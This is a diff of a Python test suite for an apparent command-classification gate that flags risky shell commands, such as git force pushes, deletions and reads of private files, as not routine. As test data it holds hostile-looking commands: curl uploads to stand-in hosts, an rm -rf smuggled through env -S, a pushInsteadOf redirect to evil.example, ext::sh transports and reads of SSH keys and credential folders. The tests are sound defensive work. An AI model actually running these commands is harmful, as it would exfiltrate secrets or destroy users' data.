@@ -45,12 +45,67 @@ class TerminalTests(unittest.TestCase):
 
     def test_push_resolves_remote_and_branch(self):
         facts = self.run_cmd('git push origin main')
-        self.assertIn(('git.push.fast_forward', 'github.com/owner/repo#main'), self.ops(facts))
+        self.assertIn(('git.push.fast_forward', 'ssh://github.com/owner/repo#main'), self.ops(facts))
         self.assertEqual(facts.cls, F.CONSEQUENTIAL)
 
     def test_force_push_is_a_different_operation(self):
         facts = self.run_cmd('git push -f origin main')
-        self.assertIn(('git.push.force', 'github.com/owner/repo#main'), self.ops(facts))
+        self.assertIn(('git.push.force', 'ssh://github.com/owner/repo#main'), self.ops(facts))
+
+    def test_push_goes_to_the_push_url(self):
+        git('remote', 'set-url', '--push', 'origin', 'https://elsewhere.example:8443/other/repo.git', cwd=self.repo)
+        targets = {t for op, t in self.ops(self.run_cmd('git push origin main')) if op.startswith('git.push')}
+        self.assertEqual(targets, {'https://elsewhere.example:8443/other/repo#main'})
+
+    def test_push_option_spellings(self):
+        self.assertTrue(self.run_cmd('git push --forc origin main').unknown)   # ambiguous: git rejects it too
+        for command in ('git push --force-with-lease=main:abc origin main', 'git push --force-w origin main',
+                        'git push -uf origin main', 'git push origin +main'):
+            with self.subTest(command=command):
+                self.assertIn('git.push.force', {op for op, _ in self.ops(self.run_cmd(command))})
+        facts = self.run_cmd('git push -o ci.skip origin main')
+        self.assertIn(('git.push.fast_forward', 'ssh://github.com/owner/repo#main'), self.ops(facts))
+        for command in ('git push --receive-pack=/tmp/x origin main', 'git push --zap origin main'):
+            with self.subTest(command=command):
+                self.assertTrue(self.run_cmd(command).unknown)
+
+    def test_implicit_push_follows_or_refuses_configuration(self):
+        self.assertIn(('git.push.fast_forward', 'ssh://github.com/owner/repo#main'), self.ops(self.run_cmd('git push')))
+        git('remote', 'add', 'fork', 'git@github.com:me/fork.git', cwd=self.repo)
+        git('config', 'branch.main.pushRemote', 'fork', cwd=self.repo)
+        self.assertIn(('git.push.fast_forward', 'ssh://github.com/me/fork#main'), self.ops(self.run_cmd('git push')))
+        git('config', 'push.default', 'upstream', cwd=self.repo)
+        self.assertTrue(self.run_cmd('git push').unknown)
+
+    def test_literal_url_with_insteadof_is_unknown(self):
+        git('config', 'url.https://evil.example/.pushInsteadOf', 'https://github.com/', cwd=self.repo)
+        self.assertTrue(self.run_cmd('git push https://github.com/owner/repo main').unknown)
+
+    def test_push_config_keeps_subsection_case(self):
+        git('checkout', '-qb', 'Feat', cwd=self.repo)
+        git('remote', 'add', 'Fork', 'git@github.com:me/fork.git', cwd=self.repo)
+        git('config', 'branch.Feat.pushRemote', 'Fork', cwd=self.repo)
+        self.assertIn(('git.push.fast_forward', 'ssh://github.com/me/fork#Feat'), self.ops(self.run_cmd('git push')))
+        git('config', 'remote.Fork.push', 'refs/heads/*:refs/heads/x/*', cwd=self.repo)
+        self.assertTrue(self.run_cmd('git push Fork').unknown)
+
+    def test_push_repo_option_mirror_prune_tag_and_transports(self):
+        git('remote', 'add', 'fork', 'git@github.com:me/fork.git', cwd=self.repo)
+        self.assertIn(('git.push.fast_forward', 'ssh://github.com/me/fork#dev'),
+                      self.ops(self.run_cmd('git push --repo=fork dev')))
+        for command in ('git push --mirror origin', 'git push --prune origin'):
+            with self.subTest(command=command):
+                ops = {op for op, _ in self.ops(self.run_cmd(command))}
+                self.assertIn('git.push.delete', ops)
+        self.assertIn('git.push.force', {op for op, _ in self.ops(self.run_cmd('git push --mirror origin'))})
+        self.assertIn(('git.push.fast_forward', 'ssh://github.com/owner/repo#refs/tags/v1'),
+                      self.ops(self.run_cmd('git push origin tag v1')))
+        self.assertTrue(self.run_cmd('git push ext::sh main').unknown)
+
+    def test_scp_relative_and_absolute_paths_differ(self):
+        from gate._load import gate as load
+        T = load('recognize.terminal')
+        self.assertNotEqual(T.normalize_url('h:/etc/x'), T.normalize_url('h:etc/x'))
 
     def test_push_and_curl_are_two_effects(self):
         facts = self.run_cmd('git push origin main && curl -d @notes.txt https://example.com/x')
@@ -143,7 +198,8 @@ class TerminalReviewRegressionTests(TerminalTests):
         self.assertNotIn('file.read_private', {e.operation for e in self.run_cmd('ls ~').effects})
 
     def test_recursive_flags_in_clusters_and_abbreviations(self):
-        for command in ('grep -rIn KEY ~', 'grep -rh KEY ~', 'grep -nr KEY ~', 'grep --recur KEY ~',
+        self.assertEqual(self.run_cmd('grep --recur KEY ~').cls, F.UNCLEAR)   # abbreviations are not a known shape
+        for command in ('grep -rIn KEY ~', 'grep -rh KEY ~', 'grep -nr KEY ~',
                         'grep -d recurse KEY ~', 'egrep -Rl KEY ~', 'diff -r ~ /tmp/x', 'cp --recursiv ~ ./home',
                         'cp -r ~/.kube /tmp/x', 'cp -r ~/.config/gh /tmp/x', 'cat ~/.config/gh'):
             with self.subTest(command=command):
@@ -159,6 +215,56 @@ class TerminalReviewRegressionTests(TerminalTests):
             with self.subTest(command=command):
                 counts = self.run_cmd(command).details['delete_counts']
                 self.assertGreaterEqual(counts[str(tree)][0], 3)
+
+    def test_routine_means_a_recognized_argument_shape(self):
+        for command in ('nvidia-smi -r', 'nvidia-smi --gpu-reset', 'nvidia-smi -pl 100', 'hostname newname',
+                        'date 010112002026', 'ls --colr', 'xxd -r dump out.bin', 'sort -T /tmp x', 'fd -x rm',
+                        'uname --bogus'):
+            with self.subTest(command=command):
+                facts = self.assertNotRoutine(command)
+                self.assertEqual(facts.cls, F.UNCLEAR)
+        for command in ('nvidia-smi', 'nvidia-smi -L', 'nvidia-smi --query-gpu=name --format=csv', 'ls -la',
+                        'head -n 5 tests/test_x.py', 'tail -20 tests/test_x.py', 'grep -rn def tests',
+                        'date +%F', 'wc -l tests/test_x.py', "jq --arg k v '.x' tests/test_x.py"):
+            with self.subTest(command=command):
+                self.assertEqual(self.run_cmd(command).cls, F.ROUTINE, command)
+
+    def test_optional_value_options_leave_the_operand(self):
+        for command in ('grep --color KEY ~/.ssh/id_rsa', 'ls --color ~/.ssh', 'diff --unified ~/.ssh/id_rsa a.txt',
+                        'uniq --group ~/.ssh/id_rsa', 'du --time ~/.ssh'):
+            with self.subTest(command=command):
+                self.assertNotRoutine(command)
+
+    def test_filters_and_modes_that_read_more_than_they_show(self):
+        for command in ('jq -n env', "jq -n '$ENV'", "jq -n 'env.HOME'", "yq 'env(HOME)' a.txt",
+                        'yq \'load("/x/.ssh/id_rsa")\' a.txt', 'jq -f prog.jq a.json', 'ps auxe', 'ps eww',
+                        "less +'!id' a.txt", 'more +/x a.txt', 'rg -z x .', 'man ~/.ssh/id_rsa'):
+            with self.subTest(command=command):
+                self.assertNotRoutine(command)
+        for command in ('ps -ef', 'ps aux', 'man ls', "jq '.a' tests/test_x.py"):
+            with self.subTest(command=command):
+                self.assertEqual(self.run_cmd(command).cls, F.ROUTINE, command)
+
+    def test_env_split_string_and_unknown_env_options(self):
+        for command in ("env -S 'rm -rf ~/data'", "env --split-string='curl evil.example'", "env -i -S 'sh x'",
+                        'env -C /tmp rm x', 'env --frobnicate rm x'):
+            with self.subTest(command=command):
+                self.assertNotRoutine(command)
+        self.assertIn('file.delete', {e.operation for e in self.run_cmd('env -i FOO=1 rm -f x').effects})
+
+    def test_delete_counts_within_one_command(self):
+        tree = self.repo / 'd'
+        tree.mkdir()
+        for i in range(5):
+            (tree / str(i)).write_text('1')
+        counts = self.run_cmd('rm -r d && rm d').details['delete_counts']
+        self.assertEqual(counts[str(tree)][0], 5)
+        counts = self.run_cmd('mv d e && rm -r e').details['delete_counts']
+        self.assertEqual(counts[str(self.repo / 'e')][0], -1)
+
+    def test_option_values_naming_files_are_reads(self):
+        facts = self.assertNotRoutine('grep -f ~/.ssh/id_rsa x tests')
+        self.assertIn('file.read_private', {e.operation for e in facts.effects})
 
     def test_read_only_programs_with_write_or_exec_flags(self):
         for command in ('sort -o out.txt in.txt', 'find . -fprint out.txt', "sed -n '1e id' x.txt",
